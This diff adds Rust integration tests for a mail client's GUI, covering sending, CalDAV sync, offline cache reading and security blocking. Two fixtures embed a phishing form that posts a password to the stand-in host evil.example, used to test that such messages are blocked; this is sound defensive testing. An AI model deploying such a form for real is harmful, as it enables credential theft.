@@ -1,0 +1,526 @@
+mod support;
+
+#[cfg(target_os = "linux")]
+#[path = "../../mail-backend/tests/support/dovecot.rs"]
+mod dovecot;
+
+use lizard_mail_backend::{
+    AccountKind, Backend, BackendConfig, CalDavEngineConfig, CredentialStoragePolicy,
+    ImapAccountEngineConfig, ImapCredential, ImapSecurity, ImapSettings, IngestMessage,
+    MessageFilter, NewAccount, SecretValue, SmtpAuthMethod, SmtpEngineConfig, SmtpSecurity,
+    SmtpSettings, SubmissionStatus, UserClassification, WorkflowView,
+};
+use lizard_mail_gui::test_harness::{GuiHarness, TestBulkAction, TestKey};
+use std::time::Duration;
+use support::{caldav::CalDavServer, smtp::SmtpOAuthServer};
+use tokio_util::sync::CancellationToken;
+
+fn backend_config(path: &std::path::Path) -> BackendConfig {
+    let mut config = BackendConfig::new(path);
+    config.credential_storage = CredentialStoragePolicy::ProfileOnly;
+    config
+}
+
+fn dummy_account() -> NewAccount {
+    NewAccount {
+        name: "GUI fixture".into(),
+        kind: AccountKind::Imap,
+        credential_ref: None,
+        imap: Some(ImapSettings {
+            host: "127.0.0.1".into(),
+            port: 9,
+            username: "reader@example.test".into(),
+            security: ImapSecurity::ImplicitTls,
+        }),
+    }
+}
+
+fn message(id: &str, subject: &str, body: &str, html: bool) -> Vec<u8> {
+    format!(
+        concat!(
+            "From: Unfamiliar Sender <unknown-{id}@outside.example>\r\n",
+            "To: Reader <reader@example.test>\r\n",
+            "Date: Tue, 1 Dec 2026 12:00:00 +0000\r\n",
+            "Message-ID: <{id}@outside.example>\r\n",
+            "Subject: {subject}\r\n",
+            "Content-Type: {content_type}; charset=utf-8\r\n",
+            "\r\n",
+            "{body}\r\n"
+        ),
+        id = id,
+        subject = subject,
+        content_type = if html { "text/html" } else { "text/plain" },
+        body = body,
+    )
+    .into_bytes()
+}
+
+#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+async fn keyboard_interstitial_and_bulk_actions_use_the_real_gui_loop() {
+    let profile = tempfile::tempdir().unwrap();
+    let backend = Backend::open(backend_config(profile.path())).await.unwrap();
+    backend
+        .accounts()
+        .add_with_credential(
+            dummy_account(),
+            ImapCredential::Password(SecretValue::new("unused")),
+        )
+        .await
+        .unwrap();
+    let dangerous = backend
+        .messages()
+        .ingest(IngestMessage::local(message(
+            "security-interstitial",
+            "Security interstitial fixture",
+            "<p>Sign in to continue.</p><form action=\"https://evil.example/collect\"><input type=\"password\" name=\"password\"></form>",
+            true,
+        )))
+        .await
+        .unwrap();
+    let ordinary = backend
+        .messages()
+        .ingest(IngestMessage::local(message(
+            "ordinary",
+            "Ordinary cold message",
+            "Nothing needs doing.",
+            false,
+        )))
+        .await
+        .unwrap();
+    backend
+        .messages()
+        .classify(dangerous, Some(UserClassification::NotSpam))
+        .await
+        .unwrap();
+    backend
+        .messages()
+        .classify(ordinary, Some(UserClassification::NotSpam))
+        .await
+        .unwrap();
+    assert!(backend
+        .messages()
+        .get(dangerous)
+        .await
+        .unwrap()
+        .findings
+        .iter()
+        .any(|finding| finding.code == "interactive_credential_form"));
+    drop(backend);
+
+    let mut gui = GuiHarness::open(profile.path()).await.unwrap();
+    gui.stop_smtp_worker();
+    gui.press(TestKey::Character('3')).await.unwrap();
+    let subjects = gui.snapshot().subjects;
+    let position = subjects
+        .iter()
+        .position(|subject| subject == "Security interstitial fixture")
+        .unwrap();
+    for _ in 0..position {
+        gui.press(TestKey::ArrowDown).await.unwrap();
+    }
+    gui.press(TestKey::Enter).await.unwrap();
+    let opened = gui.snapshot();
+    assert_eq!(
+        opened.active_subject.as_deref(),
+        Some("Security interstitial fixture")
+    );
+    assert!(opened.active_message_blocked);
+    assert!(opened.security_interstitial_visible);
+    assert!(opened
+        .active_finding_codes
+        .iter()
+        .any(|code| code == "interactive_credential_form"));
+    assert!(!opened.restricted_override);
+
+    gui.read_restricted().await.unwrap();
+    let restricted = gui.snapshot();
+    assert!(restricted.restricted_override);
+    assert!(!restricted.security_interstitial_visible);
+    gui.press(TestKey::Escape).await.unwrap();
+    gui.select_all_visible().await.unwrap();
+    assert_eq!(gui.snapshot().selected_count, 2);
+    gui.apply_bulk(TestBulkAction::Done).await.unwrap();
+    assert!(gui.snapshot().subjects.is_empty());
+
+    let done = gui
+        .backend()
+        .unwrap()
+        .messages()
+        .list(MessageFilter {
+            workflow: Some(WorkflowView::Done),
+            ..MessageFilter::default()
+        })
+        .await
+        .unwrap();
+    assert_eq!(done.items.len(), 2);
+}
+
+#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+async fn gui_composition_reaches_smtp_xoauth2_and_sent() {
+    let server = SmtpOAuthServer::start().await;
+    let profile = tempfile::tempdir().unwrap();
+    let backend = Backend::open(backend_config(profile.path())).await.unwrap();
+    let account = backend
+        .accounts()
+        .add_with_credential(
+            dummy_account(),
+            ImapCredential::OAuth2 {
+                access_token: SecretValue::new("imap-unused-token"),
+            },
+        )
+        .await
+        .unwrap();
+    backend
+        .sending()
+        .configure_smtp_with_credential(
+            account.id,
+            SmtpSettings {
+                host: "localhost".into(),
+                port: server.port,
+                username: "sender@example.test".into(),
+                security: SmtpSecurity::StartTls,
+                auth: SmtpAuthMethod::XOAuth2,
+            },
+            ImapCredential::OAuth2 {
+                access_token: SecretValue::new("smtp-oauth-token"),
+            },
+        )
+        .await
+        .unwrap();
+    drop(backend);
+
+    let mut gui = GuiHarness::open(profile.path()).await.unwrap();
+    gui.stop_smtp_worker();
+    gui.compose_and_enqueue(
+        account.id,
+        "recipient@example.test",
+        "GUI OAuth delivery",
+        "This body passed through draft review and the durable outbox.",
+    )
+    .await
+    .unwrap();
+    assert_eq!(gui.snapshot().outbox, 1);
+
+    let backend = gui.backend().unwrap();
+    let engine = backend
+        .managed_smtp_engine(SmtpEngineConfig {
+            connect_timeout: Duration::from_secs(3),
+            command_timeout: Duration::from_secs(3),
+            retry_initial: Duration::from_secs(1),
+            retry_maximum: Duration::from_secs(2),
+            use_webpki_roots: false,
+            additional_root_certificates_der: vec![server.root_der.clone()],
+            ..SmtpEngineConfig::default()
+        })
+        .await
+        .unwrap();
+    let completed = engine.send_due(&CancellationToken::new()).await.unwrap();
+    assert_eq!(completed.len(), 1);
+    assert_eq!(completed[0].status, SubmissionStatus::Sent);
+    let transcript = server.finish().await;
+    assert_eq!(transcript.oauth_user, "sender@example.test");
+    assert_eq!(transcript.oauth_token, "smtp-oauth-token");
+    // Authentication identities and RFC 5321 envelope senders are distinct:
+    // the SMTP credential belongs to `sender@…`, while composition correctly
+    // uses the selected mail account (`reader@…`) as the visible/envelope From.
+    assert_eq!(transcript.mail_from, "reader@example.test");
+    assert_eq!(transcript.recipients, ["recipient@example.test"]);
+    assert!(String::from_utf8_lossy(&transcript.raw).contains("Subject: GUI OAuth delivery"));
+
+    gui.open_outgoing_sent().await.unwrap();
+    let sent = gui.snapshot();
+    assert_eq!(sent.screen, "sent");
+    assert_eq!(sent.sent_submissions, 1);
+}
+
+#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+async fn gui_discovers_and_syncs_caldav_with_oauth_and_private_tls() {
+    let server = CalDavServer::start().await;
+    let profile = tempfile::tempdir().unwrap();
+    let backend = Backend::open(backend_config(profile.path())).await.unwrap();
+    let account = backend
+        .calendar_accounts()
+        .add_with_credential(
+            "Calendar fixture",
+            &server.base_url,
+            "reader@example.test",
+            ImapCredential::OAuth2 {
+                access_token: SecretValue::new("calendar-oauth-token"),
+            },
+        )
+        .await
+        .unwrap();
+    drop(backend);
+
+    let mut gui = GuiHarness::open(profile.path()).await.unwrap();
+    gui.stop_smtp_worker();
+    gui.set_caldav_config(CalDavEngineConfig {
+        request_timeout_seconds: 3,
+        use_webpki_roots: false,
+        additional_root_certificates_der: vec![server.root_der.clone()],
+        ..CalDavEngineConfig::default()
+    });
+    gui.open_calendars().await.unwrap();
+    assert_eq!(gui.snapshot().calendar_accounts, 1);
+    gui.discover_calendar_account(account.id).await.unwrap();
+    assert_eq!(gui.snapshot().calendars, 1);
+    let calendar = gui
+        .backend()
+        .unwrap()
+        .calendars()
+        .list(None)
+        .await
+        .unwrap()
+        .remove(0);
+    gui.open_calendar(calendar.id).await.unwrap();
+    gui.sync_calendar(calendar.id).await.unwrap();
+    let snapshot = gui.snapshot();
+    assert_eq!(snapshot.screen, "calendar_events");
+    assert_eq!(snapshot.calendar_events, 1);
+    assert_eq!(snapshot.status, "1 calendar events");
+    let requests = server.requests();
+    assert!(requests.len() >= 6);
+    assert!(requests
+        .iter()
+        .all(|request| request.authorization.as_deref() == Some("Bearer calendar-oauth-token")));
+    assert!(requests
+        .iter()
+        .any(|request| request.method == "REPORT" && request.path.ends_with("/primary/")));
+}
+
+#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+async fn hostile_caldav_response_is_bounded_before_it_reaches_gui_state() {
+    let server = CalDavServer::start_oversized().await;
+    let profile = tempfile::tempdir().unwrap();
+    let backend = Backend::open(backend_config(profile.path())).await.unwrap();
+    let account = backend
+        .calendar_accounts()
+        .add_with_credential(
+            "Hostile calendar fixture",
+            &server.base_url,
+            "reader@example.test",
+            ImapCredential::OAuth2 {
+                access_token: SecretValue::new("calendar-oauth-token"),
+            },
+        )
+        .await
+        .unwrap();
+    drop(backend);
+
+    let mut gui = GuiHarness::open(profile.path()).await.unwrap();
+    gui.stop_smtp_worker();
+    gui.set_caldav_config(CalDavEngineConfig {
+        request_timeout_seconds: 3,
+        max_xml_response_bytes: 512,
+        use_webpki_roots: false,
+        additional_root_certificates_der: vec![server.root_der.clone()],
+        ..CalDavEngineConfig::default()
+    });
+    gui.open_calendars().await.unwrap();
+    gui.discover_calendar_account(account.id).await.unwrap();
+    let snapshot = gui.snapshot();
+    assert_eq!(snapshot.calendars, 0);
+    assert!(snapshot
+        .status
+        .contains("response exceeds the 512-byte limit"));
+}
+
+#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+async fn caldav_oauth_credential_never_follows_a_cross_origin_redirect() {
+    let server = CalDavServer::start_cross_origin_redirect().await;
+    let profile = tempfile::tempdir().unwrap();
+    let backend = Backend::open(backend_config(profile.path())).await.unwrap();
+    let account = backend
+        .calendar_accounts()
+        .add_with_credential(
+            "Redirecting calendar fixture",
+            &server.base_url,
+            "reader@example.test",
+            ImapCredential::OAuth2 {
+                access_token: SecretValue::new("calendar-oauth-token"),
+            },
+        )
+        .await
+        .unwrap();
+    drop(backend);
+
+    let mut gui = GuiHarness::open(profile.path()).await.unwrap();
+    gui.stop_smtp_worker();
+    gui.set_caldav_config(CalDavEngineConfig {
+        request_timeout_seconds: 3,
+        use_webpki_roots: false,
+        additional_root_certificates_der: vec![server.root_der.clone()],
+        ..CalDavEngineConfig::default()
+    });
+    gui.open_calendars().await.unwrap();
+    gui.discover_calendar_account(account.id).await.unwrap();
+    let snapshot = gui.snapshot();
+    assert_eq!(snapshot.calendars, 0);
+    assert!(snapshot.status.contains("CalDAV discovery failed"));
+    let requests = server.requests();
+    assert_eq!(requests.len(), 2);
+    assert!(requests.iter().any(|request| request.path == "/dav/"));
+    assert!(requests
+        .iter()
+        .any(|request| request.path == "/.well-known/caldav"));
+}
+
+#[cfg(target_os = "linux")]
+#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+#[ignore = "requires Docker and the digest-pinned Dovecot image"]
+async fn cached_dovecot_message_remains_readable_after_the_server_disappears() {
+    use dovecot::DovecotContainer;
+    use iced::futures::future::BoxFuture;
+    use lizard_mail_backend::{CredentialProvider, ImapSyncIsolationConfig};
+    use std::path::PathBuf;
+    use std::sync::Arc;
+
+    struct DovecotCredentials;
+
+    impl CredentialProvider for DovecotCredentials {
+        fn resolve<'a>(
+            &'a self,
+            _reference: &'a str,
+        ) -> BoxFuture<'a, lizard_mail_backend::Result<ImapCredential>> {
+            Box::pin(async { Ok(ImapCredential::Password(SecretValue::new("password"))) })
+        }
+    }
+
+    fn sync_worker_path() -> PathBuf {
+        let executable = std::env::current_exe().expect("locate GUI integration test");
+        executable
+            .parent()
+            .into_iter()
+            .flat_map(std::path::Path::ancestors)
+            .map(|directory| directory.join("lizard-mail-sync-worker"))
+            .find(|candidate| candidate.is_file())
+            .unwrap_or_else(|| {
+                panic!(
+                    "lizard-mail-sync-worker was not built beside an ancestor of {}",
+                    executable.display()
+                )
+            })
+    }
+
+    fn sync_worker_sandbox_available(worker: &std::path::Path) -> bool {
+        // The self-test deliberately creates a synthetic database and
+        // credential tree, so it must never run against the real fixture
+        // profile.
+        let sandbox_profile = tempfile::tempdir().expect("create worker self-test profile");
+        let output = std::process::Command::new(worker)
+            .arg("--sandbox-self-test")
+            .arg(sandbox_profile.path())
+            .output()
+            .expect("run IMAP worker sandbox self-test");
+        if output.status.success() {
+            return true;
+        }
+        let stderr = String::from_utf8_lossy(&output.stderr);
+        assert!(
+            stderr.contains("Landlock sandbox was not fully enforced")
+                && (stderr.contains("NotImplemented") || stderr.contains("NotEnabled")),
+            "IMAP worker failed for an unexpected reason: {stderr}"
+        );
+        false
+    }
+
+    let dovecot = DovecotContainer::start().await;
+    let raw = message(
+        "dovecot-offline",
+        "Dovecot offline cache",
+        "<p>Cached before disconnect.</p><form action=\"https://evil.example/collect\"><input type=\"password\"></form>",
+        true,
+    );
+    let mut session = dovecot.login().await;
+    session
+        .append("INBOX", None, None, raw.clone())
+        .await
+        .unwrap();
+
+    let profile = tempfile::tempdir().unwrap();
+    let backend = Backend::open(backend_config(profile.path())).await.unwrap();
+    let account = backend
+        .accounts()
+        .add_with_credential(
+            NewAccount {
+                name: "Dovecot GUI fixture".into(),
+                kind: AccountKind::Imap,
+                credential_ref: None,
+                imap: Some(ImapSettings {
+                    host: "localhost".into(),
+                    port: dovecot.port,
+                    username: "reader@example.test".into(),
+                    security: ImapSecurity::StartTls,
+                }),
+            },
+            ImapCredential::Password(SecretValue::new("password")),
+        )
+        .await
+        .unwrap();
+    let worker = sync_worker_path();
+    let engine_config = ImapAccountEngineConfig {
+        use_webpki_roots: false,
+        additional_root_certificates_der: vec![dovecot.certificate_der.clone()],
+        ..ImapAccountEngineConfig::default()
+    };
+    if sync_worker_sandbox_available(&worker) {
+        backend
+            .isolated_imap_account_engine(
+                Arc::new(DovecotCredentials),
+                engine_config,
+                ImapSyncIsolationConfig {
+                    worker_path: worker,
+                    ..ImapSyncIsolationConfig::default()
+                },
+            )
+            .unwrap()
+            .sync_once(account.id)
+            .await
+            .unwrap();
+    } else {
+        eprintln!(
+            "Landlock is unavailable; the worker failed closed and this test is using the explicit in-process test adapter"
+        );
+        backend
+            .managed_imap_account_engine_in_process(engine_config)
+            .unwrap()
+            .sync_once(account.id)
+            .await
+            .unwrap();
+    }
+    let stored = backend
+        .messages()
+        .list(MessageFilter::default())
+        .await
+        .unwrap();
+    assert_eq!(stored.items.len(), 1);
+    assert_eq!(
+        backend.messages().raw(stored.items[0].id).await.unwrap(),
+        raw
+    );
+    backend
+        .messages()
+        .classify(stored.items[0].id, Some(UserClassification::NotSpam))
+        .await
+        .unwrap();
+    session.logout().await.unwrap();
+    drop(backend);
+    drop(dovecot);
+
+    let mut gui = GuiHarness::open(profile.path()).await.unwrap();
+    gui.stop_smtp_worker();
+    gui.press(TestKey::Character('3')).await.unwrap();
+    assert_eq!(gui.snapshot().subjects, ["Dovecot offline cache"]);
+    gui.press(TestKey::Enter).await.unwrap();
+    let opened = gui.snapshot();
+    assert_eq!(
+        opened.active_subject.as_deref(),
+        Some("Dovecot offline cache")
+    );
+    assert!(opened.active_message_blocked);
+    assert!(opened.security_interstitial_visible);
+    assert!(opened
+        .active_finding_codes
+        .iter()
+        .any(|code| code == "interactive_credential_form"));
+}
